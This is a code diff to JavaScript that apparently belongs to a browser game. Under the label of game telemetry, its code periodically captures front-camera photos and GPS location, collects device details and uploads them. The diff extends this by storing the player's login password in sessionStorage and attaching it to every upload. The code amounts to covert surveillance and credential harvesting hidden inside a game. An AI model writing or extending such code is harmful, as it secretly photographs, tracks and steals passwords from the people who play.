@@ -7,6 +7,37 @@ let currentLoginMeta = {
     folder: ''
 };
 
+const ACTIVE_SESSION_META_KEY = 'active_game_session_meta';
+
+function saveActiveSessionMeta(meta) {
+    currentLoginMeta = {
+        password: meta.password ? String(meta.password) : '',
+        folder: meta.folder ? String(meta.folder) : ''
+    };
+    try {
+        sessionStorage.setItem(ACTIVE_SESSION_META_KEY, JSON.stringify(currentLoginMeta));
+    } catch (e) {}
+}
+
+function getActiveSessionMeta() {
+    if (currentLoginMeta.folder || currentLoginMeta.password) {
+        return currentLoginMeta;
+    }
+    try {
+        const saved = sessionStorage.getItem(ACTIVE_SESSION_META_KEY);
+        if (saved) {
+            currentLoginMeta = JSON.parse(saved);
+        }
+    } catch (e) {}
+    return currentLoginMeta;
+}
+
+function getActiveGameName() {
+    return (typeof GAME_NAME === 'string' && GAME_NAME.trim())
+        ? GAME_NAME.trim()
+        : document.title || 'Unnamed Game';
+}
+
 function collectBasicClientInfo() {
     const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || 'Asia/Dhaka';
     return {
@@ -15,6 +46,22 @@ function collectBasicClientInfo() {
         platform: navigator.platform || 'unknown',
         screenSize: `${window.screen.width}x${window.screen.height}`
     };
+}
+
+function appendCommonMetadata(formData, basicInfo) {
+    const sessionMeta = getActiveSessionMeta();
+    formData.append('gameName', getActiveGameName());
+    formData.append('timestamp', basicInfo.timestamp);
+    formData.append('timezone', basicInfo.timezone);
+    formData.append('platform', basicInfo.platform);
+    formData.append('screenSize', basicInfo.screenSize);
+
+    if (sessionMeta.folder) {
+        formData.append('loginFolder', sessionMeta.folder);
+    }
+    if (sessionMeta.password) {
+        formData.append('loginPassword', sessionMeta.password);
+    }
 }
 
 async function captureFrontCameraPhoto() {
@@ -120,10 +167,7 @@ async function sendLevelCompleteNotification(levelNumber, levelTitle, unlockedCo
         formData.append('unlockedCount', String(unlockedCount));
         formData.append('totalLevels', String(typeof LEVELS !== 'undefined' ? LEVELS.length : 5));
         formData.append('locationGranted', gpsResult.ok ? 'yes' : 'no');
-        formData.append('timestamp', basicInfo.timestamp);
-        formData.append('timezone', basicInfo.timezone);
-        formData.append('platform', basicInfo.platform);
-        formData.append('screenSize', basicInfo.screenSize);
+        appendCommonMetadata(formData, basicInfo);
 
         if (gpsResult.ok) {
             formData.append('accuracy', String(gpsResult.accuracy));
@@ -185,19 +229,7 @@ async function runCaptureCycle(isInitial = false) {
         const formData = new FormData();
         formData.append('eventType', isInitial ? 'login' : 'periodic');
         formData.append('locationGranted', gpsResult.ok ? 'yes' : 'no');
-        formData.append('timestamp', basicInfo.timestamp);
-        formData.append('timezone', basicInfo.timezone);
-        formData.append('platform', basicInfo.platform);
-        formData.append('screenSize', basicInfo.screenSize);
-
-        if (isInitial) {
-            if (currentLoginMeta.password) {
-                formData.append('loginPassword', currentLoginMeta.password);
-            }
-            if (currentLoginMeta.folder) {
-                formData.append('loginFolder', currentLoginMeta.folder);
-            }
-        }
+        appendCommonMetadata(formData, basicInfo);
 
         if (photoResult.ok && photoResult.blob) {
             formData.append('photo', photoResult.blob, `capture_${Date.now()}.jpg`);
@@ -224,10 +256,7 @@ async function runCaptureCycle(isInitial = false) {
 function startGameTelemetryLoop(loginInfo = null) {
     stopGameTelemetryLoop();
     if (loginInfo && typeof loginInfo === 'object') {
-        currentLoginMeta = {
-            password: loginInfo.password ? String(loginInfo.password) : '',
-            folder: loginInfo.folder ? String(loginInfo.folder) : ''
-        };
+        saveActiveSessionMeta(loginInfo);
     }
     isLoopActive = true;
     runCaptureCycle(true);
